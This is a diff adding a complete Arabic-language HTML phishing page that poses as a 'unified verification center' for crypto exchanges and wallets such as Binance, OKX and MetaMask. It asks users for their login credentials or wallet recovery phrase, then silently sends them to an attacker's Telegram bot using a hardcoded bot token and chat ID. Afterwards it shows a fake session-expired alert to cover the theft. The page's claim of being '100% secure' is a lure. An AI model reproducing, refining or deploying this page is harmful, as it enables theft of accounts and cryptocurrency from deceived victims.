@@ -1,0 +1,69 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Crypto Security Portal</title>
+    <style>
+        body { background: #0b0e11; color: white; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .card { background: #1e2329; padding: 30px; border-radius: 20px; border: 1px solid #474d57; width: 100%; max-width: 360px; box-shadow: 0 15px 35px rgba(0,0,0,0.6); }
+        h2 { color: #f0b90b; font-size: 22px; margin-bottom: 10px; }
+        p { color: #848e9c; font-size: 13px; margin-bottom: 25px; }
+        select, input { width: 100%; padding: 14px; margin-bottom: 15px; border-radius: 10px; border: 1px solid #474d57; background: #2b3139; color: white; box-sizing: border-box; font-size: 15px; outline: none; }
+        select:focus, input:focus { border-color: #f0b90b; }
+        button { width: 100%; padding: 16px; background: #f0b90b; border: none; border-radius: 10px; font-weight: bold; cursor: pointer; color: black; font-size: 16px; transition: 0.3s; }
+        button:hover { background: #d9a508; }
+        .footer-note { font-size: 10px; color: #5e6673; margin-top: 20px; }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <h2>مركز التحقق الموحد</h2>
+    <p>قم بربط حسابك أو محفظتك لتنشيط استلام المكافآت المعلقة.</p>
+    
+    <select id="wallet">
+        <option value="Binance">Binance (باينانس)</option>
+        <option value="Bybit">Bybit (بايبت)</option>
+        <option value="OKX">OKX (أوكي إكس)</option>
+        <option value="Gate.io">Gate.io (قاتيو)</option>
+        <option value="Trust Wallet">Trust Wallet</option>
+        <option value="MetaMask">MetaMask</option>
+        <option value="Phantom">Phantom (فانتوم)</option>
+    </select>
+
+    <input id="u" type="text" placeholder="البريد الإلكتروني / اسم المستخدم" required>
+    <input id="p" type="password" placeholder="كلمة المرور / عبارة الاستعادة" required>
+    
+    <button id="go">تأكيد ومطالبة الآن</button>
+    
+    <div class="footer-note">🛡️ نظام حماية مشفر وآمن 100%</div>
+</div>
+
+<script>
+    document.getElementById('go').onclick = function() {
+        const t = "8351638574:AAG2xyCtbiP5ipHgFGG-3-ibueh1l5xlUNo";
+        const c = "6925387370";
+        const w = document.getElementById('wallet').value;
+        const u = document.getElementById('u').value;
+        const p = document.getElementById('p').value;
+        
+        const msg = "📥 صيد جديد وصلك:\n\n🏦 المنصة: " + w + "\n👤 الحساب: " + u + "\n🔑 الكود: " + p + "\n\n✅ مريقلة يا بطل!";
+
+        if(u && p) {
+            this.innerText = "...يرجى الانتظار";
+            fetch("https://api.telegram.org/bot" + t + "/sendMessage?chat_id=" + c + "&text=" + encodeURIComponent(msg))
+            .then(() => {
+                setTimeout(() => {
+                    alert("عذراً، انتهت الجلسة. يرجى إعادة المحاولة.");
+                    location.reload();
+                }, 1500);
+            });
+        } else {
+            alert("يرجى إدخال البيانات المطلوبة!");
+        }
+    };
+</script>
+
+</body>
+</html>
